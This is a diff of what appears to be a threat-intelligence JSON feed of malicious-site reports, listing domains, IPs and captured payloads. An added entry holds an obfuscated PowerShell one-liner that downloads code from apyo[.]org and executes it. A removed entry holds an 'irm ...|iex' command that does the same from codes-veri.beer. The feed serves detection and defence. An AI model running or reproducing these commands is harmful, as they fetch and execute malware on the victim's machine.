@@ -1,5 +1,20 @@
 [
   {
+    "UrlDomain": "danielnixon.co.uk",
+    "DeliveryUrl": [
+      "apyo.org"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "159.65.28.10"
+    ],
+    "Related": [],
+    "Payload": "powershell \"for(){$vach={&($($rqzk='';(0x69, 0x65, 0x78)|%{$rqzk=$rqzk+[char]$_};$rqzk)) $($u='https://' + 'apyo[.]org/k0Wh'; & {&($($rvmc='';(0x69, 0x72, 0x6d)|%{$rvmc=$rvmc+[char]$_};$rvmc)) $u})}; $x={& $vach}; & $x;break}\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx4dhv9e0g7q0omlakefaou1",
+    "ScannedAt": "2026-12-01T07:26:00.392000+00:00"
+  },
+  {
     "UrlDomain": "papatty.ir",
     "DeliveryUrl": [
       "script.google.com",
@@ -1013,35 +1028,5 @@
     ],
     "ReportId": "cmx2zgs2t0w230omlo6lvut9c",
     "ScannedAt": "2026-11-30T08:05:28.797000+00:00"
-  },
-  {
-    "UrlDomain": "chijandel.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "193.141.3.65"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/bc6e196329ca2253",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29933711",
-        "Type": "Reference"
-      },
-      {
-        "Value": "ex",
-        "Type": "Hostname"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/bc6e196329ca2253'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/bc6e196329ca2253"
-    ],
-    "ReportId": "cmx2xlgo90vre0omluqsq4zx7",
-    "ScannedAt": "2026-11-30T07:13:08.024000+00:00"
   }
 ]
